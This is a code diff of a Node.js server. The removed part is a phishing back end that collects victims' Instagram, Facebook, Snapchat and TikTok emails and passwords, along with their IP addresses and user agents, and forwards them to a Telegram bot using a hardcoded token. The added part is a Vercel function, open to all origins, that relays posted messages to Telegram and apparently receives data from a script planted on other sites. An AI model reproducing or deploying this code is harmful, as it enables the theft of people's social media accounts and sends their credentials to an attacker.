@@ -1,126 +1,48 @@
-const http = require('http');
-const https = require('https');
-const url = require('url');
+// api/test.js  — RECEIVER (Vercel serverless function)
+// URL after deploy: https://YOUR-PROJECT.vercel.app/api/test
+// Set BOT_TOKEN and CHAT_ID in Vercel -> Project -> Settings -> Environment Variables
 
-const botToken = "9126912201:AAFX4g0NHoqVDs-xasvy7z5if6V-KWwg8ZM";
+module.exports = async (req, res) => {
+  // CORS so the JS sender can call it from any website
+  res.setHeader("Access-Control-Allow-Origin", "*");
+  res.setHeader("Access-Control-Allow-Methods", "POST, OPTIONS");
+  res.setHeader("Access-Control-Allow-Headers", "Content-Type");
 
-const server = http.createServer(async (req, res) => {
-    res.setHeader('Content-Type', 'application/json');
+  if (req.method === "OPTIONS") return res.status(204).end();
+  if (req.method !== "POST") {
+    return res.status(405).json({ ok: false, error: "Use POST method" });
+  }
 
-    const parsedUrl = url.parse(req.url, true);
-    const query = parsedUrl.query;
-    const ipAddress = req.socket.remoteAddress;
-    const userAgent = req.headers['user-agent'] || '';
+  const BOT_TOKEN = process.env.BOT_TOKEN;
+  const CHAT_ID = process.env.CHAT_ID;
+  if (!BOT_TOKEN || !CHAT_ID) {
+    return res.status(500).json({ ok: false, error: "BOT_TOKEN or CHAT_ID not set on Vercel" });
+  }
 
-    if ((req.method === 'GET' || req.method === 'POST') && query.method) {
-        const method = query.method;
+  // Vercel parses JSON and form-urlencoded bodies automatically
+  let body = req.body || {};
+  if (typeof body === "string") {
+    try { body = JSON.parse(body); } catch { body = Object.fromEntries(new URLSearchParams(body)); }
+  }
 
-        if (method === 'insta' && query.username && query.email && query.pass && query.id) {
-            const username = query.username;
-            const email = query.email;
-            const password = query.pass;
-            const chatID = query.id;
+  const reciver = body.reciver || body.receiver;
+  const message = body.message;
+  if (!reciver || !message) {
+    return res.status(400).json({ ok: false, error: "reciver and message are required" });
+  }
 
-            const message = `<b>New Instagram Account Data</b>\n\n<b>🙂 Victim Username :</b> ${username} \n\n<b>🔆 Email/Number :</b> <code>${email}</code> \n<b>📛 Password :</b> <code>${password}</code>\n\n<b>User IP Address :</b> ${ipAddress} \n<b>UserAgent :</b> ${userAgent}`;
+  const text = `New Email\nReciver: ${reciver}\nMessage: ${message}`;
 
-            const data = new URLSearchParams({
-                chat_id: chatID,
-                text: message,
-                parse_mode: 'HTML'
-            });
-
-            try {
-                const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage?${data.toString()}`);
-                if (response.ok) {
-                    res.end(JSON.stringify({ success: true }));
-                } else {
-                    res.end(JSON.stringify({ success: false, message: 'Failed to send the message' }));
-                }
-            } catch (err) {
-                res.end(JSON.stringify({ success: false, message: 'Failed to send the message' }));
-            }
-
-        } else if (method === 'facebook' && query.email && query.password) {
-            const email = query.email;
-            const password = query.password;
-            const chatID = query.id;
-
-            const message = `<b>New Snapchat Account Details</b>\n\n<b>🔆 Email :</b> <code>${email}</code>\n<b>📛 Password :</b> <code>${password}</code>\n\n<b>User IP Address :</b> ${ipAddress} \n<b>UserAgent :</b> ${userAgent}`;
-
-            const data = new URLSearchParams({
-                chat_id: chatID,
-                text: message,
-                parse_mode: 'HTML'
-            });
-
-            try {
-                const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage?${data.toString()}`);
-                if (response.ok) {
-                    res.end(JSON.stringify({ success: true }));
-                } else {
-                    res.end(JSON.stringify({ success: false, message: 'Failed to send the message' }));
-                }
-            } catch (err) {
-                res.end(JSON.stringify({ success: false, message: 'Failed to send the message' }));
-            }
-
-        } else if (method === 'snapchat' && query.logmail && query.logpass && query.id) {
-            const logmail = query.logmail;
-            const logpass = query.logpass;
-            const chatID = query.id;
-
-            const message = `<b>New Snapchat Account Data</b>\n\n<b>🔆 Email :</b> <code>${logmail}</code>\n<b>📛 Password :</b> <code>${logpass}</code>\n\n<b>User IP Address :</b> ${ipAddress} \n<b>UserAgent :</b> ${userAgent}`;
-
-            const data = new URLSearchParams({
-                chat_id: chatID,
-                text: message,
-                parse_mode: 'HTML'
-            });
-
-            try {
-                const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage?${data.toString()}`);
-                if (response.ok) {
-                    res.end(JSON.stringify({ success: true }));
-                } else {
-                    res.end(JSON.stringify({ success: false, message: 'Failed to send the message' }));
-                }
-            } catch (err) {
-                res.end(JSON.stringify({ success: false, message: 'Failed to send the message' }));
-            }
-
-        } else if (method === 'Tiktok' && query.email && query.password) {
-            // Note: PHP code references undefined variables $logmail and $logpass here; converted to query.email and query.password safely.
-            const email = query.email;
-            const password = query.password;
-
-            const message = `<b>New TikTok Data</b>\n\n<b>🔆 Email :</b> <code>${email}</code>\n<b>📛 Password :</b> <code>${password}</code>\n\n<b>User IP Address :</b> ${ipAddress} \n<b>UserAgent :</b> ${userAgent}`;
-
-            const data = new URLSearchParams({
-                chat_id: "7336312975",
-                text: message,
-                parse_mode: 'HTML'
-            });
-
-            try {
-                const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage?${data.toString()}`);
-                if (response.ok) {
-                    res.end(JSON.stringify({ success: true }));
-                } else {
-                    res.end(JSON.stringify({ success: false, message: 'Failed to send the message' }));
-                }
-            } catch (err) {
-                res.end(JSON.stringify({ success: false, message: 'Failed to send the message' }));
-            }
-
-        } else {
-            res.end(JSON.stringify({ success: false, message: 'Invalid method or missing parameters' }));
-        }
-    } else {
-        res.end(JSON.stringify({ success: false, message: 'Request method not supported or no method specified' }));
-    }
-});
-
-const PORT = process.global?.PORT || 3000;
-server.listen(PORT, () => {
-    console.log(`Server is running on port ${PORT}`);
-});
+  try {
+    const tg = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: CHAT_ID, text }),
+    });
+    const result = await tg.json();
+    if (!result.ok) throw new Error(result.description || "Telegram error");
+    return res.status(200).json({ ok: true, sent: text });
+  } catch (err) {
+    return res.status(500).json({ ok: false, error: err.message });
+  }
+};
